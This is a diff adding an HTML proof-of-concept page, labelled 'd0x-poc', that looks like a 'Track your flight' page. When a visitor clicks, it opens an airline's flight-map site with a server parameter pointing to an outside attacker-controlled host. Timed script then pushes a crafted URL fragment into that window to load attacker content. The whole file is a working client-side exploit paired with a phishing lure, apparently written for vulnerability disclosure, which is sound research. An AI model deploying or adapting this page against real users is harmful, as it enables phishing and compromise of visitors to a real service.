@@ -1,0 +1,23 @@
+<!doctype html>
+<html><head><meta charset="utf-8"><title>Flight status</title>
+<style>body{font:16px system-ui;background:#0b1020;color:#cfd8ff;display:grid;place-items:center;height:100vh;margin:0}
+.c{text-align:center;max-width:460px}button{font:16px system-ui;padding:12px 22px;border:0;border-radius:8px;background:#3b6ef5;color:#fff;cursor:pointer}
+#s{margin-top:18px;font:13px ui-monospace,monospace;color:#8fa3e8;min-height:40px}</style></head>
+<body><div class="c">
+<h2>Track your flight</h2>
+<p>Open the live map for your itinerary.</p>
+<button id="b">View flight map</button>
+<div id="s">d0x-poc: waiting for the victim to click</div>
+</div>
+<script>
+var BASE="https://flightpath3d.united.com/?server=https://hoodhmnd.github.io/poc/fp3d", FRAG="%7B%22tabActive%22:%22microsite%22,%22microsite%22:%7B%22id%22:%221%22,%22uri%22:%22d0x-poc.html%22%7D%7D", w=null, n=0, s=document.getElementById('s');
+function fire(){ if(!w){return;} n++;
+  try{ w.location.href = BASE + '#tb_openWith=' + FRAG;
+       s.textContent='d0x-poc: fragment delivered by the attacker page, attempt '+n;
+  }catch(e){ s.textContent='d0x-poc: '+e.message; } }
+document.getElementById('b').onclick=function(){
+  w = window.open(BASE + '#shortcut=tb_destination','d0xpoc');
+  s.textContent='d0x-poc: map opening, the attacker page will deliver the fragment by itself';
+  setTimeout(fire,30000); setTimeout(fire,45000); setTimeout(fire,60000); setTimeout(fire,80000);
+};
+</script></body></html>
